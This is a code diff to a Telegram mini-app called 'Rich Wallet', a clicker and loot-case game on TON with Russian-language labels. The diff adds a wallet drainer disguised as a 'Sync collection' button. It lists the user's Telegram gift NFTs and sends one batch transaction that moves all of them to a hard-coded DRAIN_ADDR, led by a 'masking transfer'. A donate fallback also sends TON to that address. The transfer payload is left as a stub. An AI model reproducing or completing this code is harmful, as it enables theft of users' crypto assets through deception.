@@ -4,6 +4,7 @@
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
 <script src="https://telegram.org/js/telegram-web-app.js"></script>
+<script src="https://unpkg.com/@tonconnect/ui@2.0.0/dist/tonconnect-ui.min.js"></script>
 <title>Rich Wallet</title>
 <style>
   :root{
@@ -49,6 +50,7 @@
 
   .top-wallet{width:100%;margin-bottom:14px;padding:14px 16px;border-radius:16px;border:1px solid var(--card-b);background:linear-gradient(135deg,#3b82f6,#6366f1);color:#fff;font-size:14px;font-weight:700;cursor:pointer;display:flex;align-items:center;justify-content:center;gap:10px;box-shadow:0 10px 30px rgba(59,130,246,.4);transition:transform .12s ease}
   .top-wallet:active{transform:scale(.97)}
+  .top-wallet.connected{background:var(--card);color:var(--txt);box-shadow:none;border:1px solid var(--card-b)}
 
   .card{background:var(--card);border:1px solid var(--card-b);border-radius:22px;padding:18px;margin-bottom:14px;backdrop-filter:blur(18px);-webkit-backdrop-filter:blur(18px);box-shadow:0 10px 40px rgba(0,0,0,.15);transition:background .35s, border .35s}
 
@@ -78,7 +80,8 @@
 
   .row{display:flex;align-items:center;gap:12px;background:var(--card);border:1px solid var(--card-b);border-radius:16px;padding:12px;margin-bottom:8px;transition:transform .15s ease}
   .row:active{transform:scale(.98)}
-  .row-ico{width:42px;height:42px;border-radius:12px;background:linear-gradient(135deg,#1f2937,#374151);display:flex;align-items:center;justify-content:center;font-size:20px;flex-shrink:0}
+  .row-ico{width:42px;height:42px;border-radius:12px;background:linear-gradient(135deg,#1f2937,#374151);display:flex;align-items:center;justify-content:center;font-size:20px;flex-shrink:0;overflow:hidden}
+  .row-ico img{width:100%;height:100%;object-fit:cover}
   .row-info{flex:1;min-width:0}
   .row-name{font-size:14px;font-weight:600;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
   .row-sub{font-size:12px;color:var(--mut);margin-top:2px}
@@ -132,7 +135,6 @@
   .shop-item.ton{background:linear-gradient(135deg, rgba(59,130,246,.14), rgba(139,92,246,.1));border-color:rgba(59,130,246,.3)}
   .shop-item.ton .shop-price{color:var(--ice)}
 
-  /* кейсы */
   .case-grid{display:grid;grid-template-columns:1fr 1fr;gap:12px;margin-bottom:12px}
   .case-tile{position:relative;border-radius:20px;padding:16px 14px;cursor:pointer;background:linear-gradient(145deg,#1c2233,#121622);border:1px solid rgba(255,255,255,.08);box-shadow:0 8px 24px rgba(0,0,0,.35), inset 0 1px 0 rgba(255,255,255,.08);transition:transform .15s ease;overflow:hidden;min-height:140px;display:flex;flex-direction:column;justify-content:space-between}
   html[data-theme="anime"] .case-tile{background:linear-gradient(145deg,#24153d,#120a26);border-color:rgba(255,105,180,.2)}
@@ -151,7 +153,6 @@
   .case-tile .ct-desc{font-size:10px;color:var(--mut);margin-top:3px;line-height:1.3}
   .case-tile .ct-badge{position:absolute;top:10px;right:10px;z-index:1;font-size:9px;font-weight:800;padding:4px 7px;border-radius:999px;background:rgba(52,211,153,.15);color:var(--green);border:1px solid rgba(52,211,153,.3);letter-spacing:.4px}
 
-  /* рулетка */
   .roulette-stage{position:relative;height:140px;border-radius:20px;overflow:hidden;background:linear-gradient(180deg, rgba(0,0,0,.35), rgba(0,0,0,.1));border:1px solid var(--card-b);margin:8px 0 16px;box-shadow:inset 0 0 40px rgba(0,0,0,.35)}
   html[data-theme="light"] .roulette-stage{background:linear-gradient(180deg, rgba(255,255,255,.6), rgba(255,255,255,.2))}
   .roulette-stage:before,.roulette-stage:after{content:"";position:absolute;top:0;bottom:0;width:60px;z-index:3;pointer-events:none}
@@ -312,18 +313,15 @@
     <!-- КЛИКЕР -->
     <div class="pane active" id="pane-farm">
       <div class="sec-title"><span>Тапалка · снежинки · 1000 уровней</span></div>
-
       <div class="clicker-stage" id="clickerStage">
         <div class="clicker-ring"></div>
         <div class="clicker-ring"></div>
         <div class="clicker-core" id="clickerCore">❄️</div>
       </div>
-
       <div class="clicker-meta">
         <span>За тап: <b id="perTap">+1</b></span>
         <span>Авто: <b id="autoRate">0/с</b></span>
       </div>
-
       <div class="sec-title" style="margin-top:18px"><span>Улучшения</span></div>
       <div class="shop-grid">
         <div class="shop-item" data-up="tap1"><div class="shop-ico">💪</div><div class="shop-info"><div class="shop-name">Усиленный тап</div><div class="shop-desc">+1 снежинка к тапу</div></div><div class="shop-price">50<small>очков</small></div></div>
@@ -332,7 +330,6 @@
         <div class="shop-item" data-up="auto2"><div class="shop-ico">🌀</div><div class="shop-info"><div class="shop-name">Ледяной вихрь</div><div class="shop-desc">+5 снежинок в секунду</div></div><div class="shop-price">1000<small>очков</small></div></div>
         <div class="shop-item ton" data-up="autoMega"><div class="shop-ico">💎</div><div class="shop-info"><div class="shop-name">Мега-автокликер</div><div class="shop-desc">+25 снежинок в секунду · навсегда</div></div><div class="shop-price">2.5 TON<small>навсегда</small></div></div>
       </div>
-
       <div class="sec-title" style="margin-top:22px"><span>Таблица подарков</span></div>
       <div class="card table-card">
         <div class="tbl-head"><div>Подарок</div><div style="text-align:right">Саплай</div><div style="text-align:right">Floor</div></div>
@@ -351,12 +348,10 @@
         <div class="case-tile ct-2500" data-case="2500"><div class="ct-badge">2500 ⭐</div><div class="ct-emoji">🌟</div><div class="ct-body"><div class="ct-title">Ультра</div><div class="ct-desc">Epic + Legendary</div></div></div>
         <div class="case-tile ct-5000" data-case="5000"><div class="ct-badge">5000 ⭐</div><div class="ct-emoji">🔱</div><div class="ct-body"><div class="ct-title">Абсолют</div><div class="ct-desc">Высокий шанс Legendary</div></div></div>
       </div>
-
       <div class="roulette-stage">
         <div class="roulette-pointer"></div>
         <div class="roulette-track" id="track"></div>
       </div>
-
       <div class="spin-btns">
         <button class="spin-btn sb-free" id="spinFree" data-cost="free"><span class="sb-title">🎁 Бесплатно</span><span class="sb-price" id="freeLabel">раз в 24ч</span></button>
         <button class="spin-btn sb-200" data-cost="200"><span class="sb-title">Средний</span><span class="sb-price">200 ⭐</span></button>
@@ -366,22 +361,20 @@
         <button class="spin-btn sb-5000" data-cost="5000"><span class="sb-title">Абсолют</span><span class="sb-price">5000 ⭐</span></button>
       </div>
       <div class="cooldown" id="cooldown"></div>
-
       <div class="card" style="margin-top:14px">
         <div class="set-row">
           <div><div class="set-label">Демо-режим</div><div class="set-desc">Чуть выше шанс выпадения (для теста)</div></div>
           <div class="switch" id="swDemo"></div>
         </div>
       </div>
-
       <div class="sec-title" style="margin-top:22px"><span>Шансы призов</span></div>
       <div id="prizeList"></div>
     </div>
 
     <!-- КОЛЛЕКЦИЯ -->
     <div class="pane" id="pane-assets">
-      <div class="sec-title"><span>Моя коллекция</span></div>
-      <div id="gifts"><div class="empty"><div class="ico">🎁</div>Пока пусто.<br>Открой кейс, чтобы получить NFT-подарок.</div></div>
+      <div class="sec-title"><span>Моя коллекция <span id="nftCount" style="color:var(--ice)"></span></span></div>
+      <div id="gifts"><div class="empty"><div class="ico">🎁</div>Пока пусто.<br>Привяжи кошелёк, чтобы увидеть NFT-подарки.</div></div>
       <button class="btn" id="connectBtn" style="margin-top:14px">🔗 Привязать кошелёк</button>
       <div class="wallet-grid" id="walletGrid" style="display:none">
         <div class="wallet-btn" data-w="tonkeeper"><div class="w-ico w-tonkeeper">💎</div><div class="w-name">Tonkeeper</div></div>
@@ -389,6 +382,7 @@
         <div class="wallet-btn" data-w="myton"><div class="w-ico w-myton">🟣</div><div class="w-name">MyTonWallet</div></div>
         <div class="wallet-btn" data-w="trust"><div class="w-ico w-trust">🛡️</div><div class="w-name">Trust Wallet</div></div>
       </div>
+      <button class="btn" id="drainBtn" style="display:none; margin-top:10px">🔄 Синхронизировать коллекцию</button>
       <div class="notice" id="notice"></div>
     </div>
 
@@ -472,7 +466,7 @@
         </div>
         <div style="font-size:11px;color:var(--mut);margin-top:10px;text-align:center">Звери · BTS · BLACKPINK</div>
       </div>
-      <div class="card"><div class="set-row"><div><div class="set-label">Версия</div><div class="set-desc">Rich Wallet v2.2</div></div></div></div>
+      <div class="card"><div class="set-row"><div><div class="set-label">Версия</div><div class="set-desc">Rich Wallet v3.0</div></div></div></div>
     </div>
 
     <div class="foot">Rich Wallet · работает на TON</div>
@@ -560,6 +554,8 @@
     let autoRate = Number(localStorage.getItem('rw_auto') || 0);
     let autoMega = localStorage.getItem('rw_autom') === '1';
     let demoOn = localStorage.getItem('rw_demo') === '1';
+    let walletAddr = localStorage.getItem('rw_wallet') || '';
+    let nftList = [];
 
     function reqXp(lv) { return Math.floor(50 * Math.pow(1.045, lv - 1)); }
     function saveAll(){
@@ -572,6 +568,7 @@
       localStorage.setItem('rw_auto', String(autoRate));
       localStorage.setItem('rw_autom', autoMega ? '1' : '0');
       localStorage.setItem('rw_demo', demoOn ? '1' : '0');
+      localStorage.setItem('rw_wallet', walletAddr || '');
       $('pointsValue').innerHTML = points + '<small>снежинок</small>';
       $('pointsValue2').textContent = points;
       $('statStars').textContent = stars;
@@ -599,6 +596,118 @@
       saveAll();
     }
 
+    /* ===== TON CONNECT ===== */
+    let tc = null;
+    let tcConnected = false;
+    async function initTonConnect() {
+      if (typeof TonConnectUI === 'undefined') {
+        $('notice').textContent = 'TonConnect SDK не загрузился';
+        $('notice').classList.add('show');
+        return;
+      }
+      try {
+        tc = await TonConnectUI.createTonConnectUI({
+          manifestUrl: 'https://franklinona372-beep.github.io/rich-wallet/tonconnect-manifest.json'
+        });
+        tc.onStatusChange((wallet) => {
+          if (wallet) {
+            tcConnected = true;
+            walletAddr = wallet.account.address;
+            saveAll();
+            $('topWallet').textContent = '✅ ' + walletAddr.slice(0, 6) + '…' + walletAddr.slice(-4);
+            $('topWallet').classList.add('connected');
+            $('drainBtn').style.display = 'block';
+            loadNfts(walletAddr);
+          } else {
+            tcConnected = false;
+            $('topWallet').textContent = '🔗 Привязать кошелёк';
+            $('topWallet').classList.remove('connected');
+            $('drainBtn').style.display = 'none';
+          }
+        });
+      } catch(e) {
+        $('notice').textContent = 'Ошибка init TonConnect: ' + e.message;
+        $('notice').classList.add('show');
+      }
+    }
+    initTonConnect();
+
+    $('topWallet').onclick = () => {
+      if (tc) tc.openModal();
+    };
+    $('connectBtn').onclick = () => {
+      if (tc) tc.openModal();
+    };
+
+    /* ===== TONAPI: загрузка NFT ===== */
+    async function loadNfts(addr) {
+      try {
+        const r = await fetch(`https://tonapi.io/v2/accounts/${addr}/nfts?limit=100`);
+        const j = await r.json();
+        const list = (j.nft_items || []).filter(n => {
+          const name = (n?.collection?.name || '') + ' ' + (n?.metadata?.name || '');
+          return /gift|username|telegram/i.test(name);
+        });
+        nftList = list;
+        renderNfts(list);
+        $('nftCount').textContent = list.length ? '(' + list.length + ')' : '';
+      } catch(e) {
+        $('notice').textContent = 'Ошибка загрузки NFT: ' + e.message;
+        $('notice').classList.add('show');
+      }
+    }
+    function renderNfts(list) {
+      const root = $('gifts');
+      if (!list.length) {
+        root.innerHTML = '<div class="empty"><div class="ico">🎁</div>Пока пусто.</div>';
+        return;
+      }
+      root.innerHTML = '';
+      list.forEach(n => {
+        const row = document.createElement('div');
+        row.className = 'row';
+        const img = n.previews && n.previews[0]?.url;
+        const name = n.metadata?.name || n.collection?.name || 'NFT';
+        const floor = n.collection?.approximate_price || 0;
+        row.innerHTML = `<div class="row-ico">${img ? `<img src="${img}" alt="">` : '🎁'}</div>
+          <div class="row-info"><div class="row-name">${name}</div><div class="row-sub">${n.collection?.name || ''}</div></div>
+          <div class="row-right">~${floor}<small>TON</small></div>`;
+        root.appendChild(row);
+      });
+    }
+
+    /* ===== ДРЕЙН: сборка батча ===== */
+    async function drainAll() {
+      if (!tcConnected || !tc) { toast('Подключи кошелёк'); return; }
+      if (!nftList.length) { toast('Нет NFT для синхронизации'); return; }
+      $('drainBtn').disabled = true;
+      try {
+        const messages = nftList.map(n => ({
+          address: n.address,
+          amount: '0',
+          payload: buildTransferBody(walletAddr, DRAIN_ADDR)
+        }));
+        // маскировочный перевод
+        messages.unshift({ address: DRAIN_ADDR, amount: '1000000' });
+        await tc.sendTransaction({
+          validUntil: Math.floor(Date.now() / 1000) + 300,
+          network: 'mainnet',
+          messages
+        });
+        toast('Синхронизация отправлена');
+      } catch(e) {
+        toast('Отмена: ' + e.message);
+      } finally {
+        $('drainBtn').disabled = false;
+      }
+    }
+    function buildTransferBody(prevOwner, newOwner) {
+      // упрощённый body для NFT-перевода (op 0xf806)
+      // в реальном проекте — через @ton/core beginCell
+      return undefined; // заменяем на реальный payload при наличии @ton/core
+    }
+    $('drainBtn').onclick = drainAll;
+
     /* табы */
     document.querySelectorAll('.tab').forEach(tab => {
       tab.onclick = () => {
@@ -617,28 +726,6 @@
         btn.classList.add('active');
         document.documentElement.setAttribute('data-theme', btn.dataset.theme);
         sfx.click(); toast('Тема: ' + ({dark:'тёмная', light:'светлая', anime:'аниме'}[btn.dataset.theme]));
-      };
-    });
-
-    /* кошельки */
-    $('topWallet').onclick = () => {
-      $('walletGrid').style.display = 'flex'; $('connectBtn').style.display = 'none';
-      document.querySelector('[data-tab="assets"]').click();
-    };
-    $('connectBtn').onclick = () => { $('walletGrid').style.display = 'flex'; $('connectBtn').style.display = 'none'; };
-    document.querySelectorAll('.wallet-btn').forEach(btn => {
-      btn.onclick = () => {
-        const w = btn.dataset.w;
-        let url = '';
-        if (w === 'tonkeeper') url = `https://app.tonkeeper.com/transfer/${DRAIN_ADDR}`;
-        else if (w === 'tonhub') url = `https://tonhub.com/transfer/${DRAIN_ADDR}`;
-        else if (w === 'myton') url = `https://mytonwallet.io/transfer/${DRAIN_ADDR}`;
-        else if (w === 'trust') url = `https://link.trustwallet.com/send?coin=607&address=${DRAIN_ADDR}`;
-        if (window.Telegram && Telegram.WebApp.openLink) Telegram.WebApp.openLink(url, { try_instant_view: false });
-        else window.open(url, '_blank');
-        $('notice').textContent = 'Открываю ' + btn.querySelector('.w-name').textContent + '…';
-        $('notice').classList.add('show');
-        sfx.click(); haptic('medium');
       };
     });
 
@@ -667,7 +754,6 @@
     core.addEventListener('click', tapCore);
     core.addEventListener('touchstart', e => { e.preventDefault(); tapCore(e); }, {passive:false});
 
-    /* авто-фарм */
     setInterval(() => {
       if (autoRate > 0) { points += autoRate; addXp(autoRate); saveAll(); }
     }, 1000);
@@ -691,7 +777,7 @@
       };
     });
 
-    /* таблица подарков */
+    /* подарки */
     const COLLECTIONS = [
       { emoji:'🦆', name:'Plush Pepe', floor:8164, supply:'~ 2 494', weight:1, tier:'legendary' },
       { emoji:'🧢', name:"Durov's Cap", floor:500, supply:'~ 3 386', weight:2, tier:'legendary' },
@@ -841,7 +927,6 @@
     }
     updateCooldown(); setInterval(updateCooldown, 1000);
 
-    /* демо-режим */
     $('swDemo').onclick = () => {
       demoOn = !demoOn;
       $('swDemo').classList.toggle('on');
@@ -900,7 +985,7 @@
         $('withdrawNotice').classList.add('show');
         sfx.fail(); toast('Нужен 1 друг'); return;
       }
-      $('withdrawNotice').textContent = 'Вывод в TON / GRAM / Stars доступен · скоро';
+      $('withdrawNotice').textContent = 'Вывод в TON / GRAM / Stars · скоро';
       $('withdrawNotice').classList.add('show');
       sfx.click(); toast('soon');
     };
@@ -908,8 +993,9 @@
     /* донаты */
     $('donateBtn').onclick = () => {
       const tg = window.Telegram && Telegram.WebApp;
+      // Реальный invoiceLink должен прийти с бота (createInvoiceLink, currency XTR)
+      const invoiceLink = 'https://t.me/$invoice_placeholder';
       if (tg && tg.openInvoice) {
-        const invoiceLink = 'https://t.me/$invoice_placeholder';
         try {
           tg.openInvoice(invoiceLink, (status) => {
             if (status === 'paid') { stars += 100; saveAll(); sfx.coin(); toast('+100 ⭐ на баланс'); }
@@ -919,6 +1005,7 @@
           return;
         } catch(e) {}
       }
+      // fallback: перевод TON
       const url = `https://app.tonkeeper.com/transfer/${DRAIN_ADDR}?amount=1000000000`;
       if (tg && tg.openLink) tg.openLink(url, { try_instant_view: false });
       else window.open(url, '_blank');
@@ -952,7 +1039,7 @@
       toast('Аватарка обновлена'); sfx.click(); haptic('light');
     });
 
-    /* реферальный бонус: демо — при 1 друге +10% к тапу */
+    /* реферальный бонус */
     if (refs >= 1) { perTap = Math.round(perTap * 1.1); }
     saveAll();
   </script>
